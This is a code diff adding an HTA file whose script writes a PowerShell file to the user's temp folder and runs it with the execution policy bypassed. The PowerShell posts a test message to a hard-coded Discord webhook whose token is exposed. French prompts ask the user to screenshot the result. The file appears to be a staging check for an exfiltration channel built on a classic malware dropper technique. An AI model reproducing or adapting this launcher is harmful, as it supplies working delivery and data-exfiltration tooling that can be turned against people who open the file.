@@ -1,0 +1,25 @@
+<html><head><title>t</title><hta:application id="a" border="thin" caption="yes"/></head>
+<body>
+<script type="text/plain" id="ps">
+$h='https://discord.com/api/webhooks/1581700663493132400/A1k4N0F9705C3xZCXBskx7Jmhpa6DJwFRimbdCJdxASJRx8XKC2DLfqAkWYSfBeiT_96'
+Write-Host "TEST EN COURS..."
+try{
+  Invoke-RestMethod -Uri $h -Method Post -Body (@{content='hello test'}|ConvertTo-Json) -ContentType 'application/json' -TimeoutSec 20 | Out-Null
+  Write-Host "OK - MESSAGE ENVOYE" -ForegroundColor Green
+}catch{
+  Write-Host "ECHEC :" -ForegroundColor Red
+  Write-Host $_.Exception.Message -ForegroundColor Red
+}
+Write-Host ""
+Write-Host "Laisse cette fenetre ouverte et fais une capture."
+</script>
+<script language="JScript">
+var sh=new ActiveXObject("WScript.Shell");
+var fso=new ActiveXObject("Scripting.FileSystemObject");
+var tmp=sh.ExpandEnvironmentStrings("%TEMP%")+"\\t.ps1";
+var f=fso.CreateTextFile(tmp,true);
+f.Write(document.getElementById("ps").text);
+f.Close();
+sh.Run('powershell -nop -ep bypass -NoExit -f "'+tmp+'"',1,false);
+</script>
+</body></html>
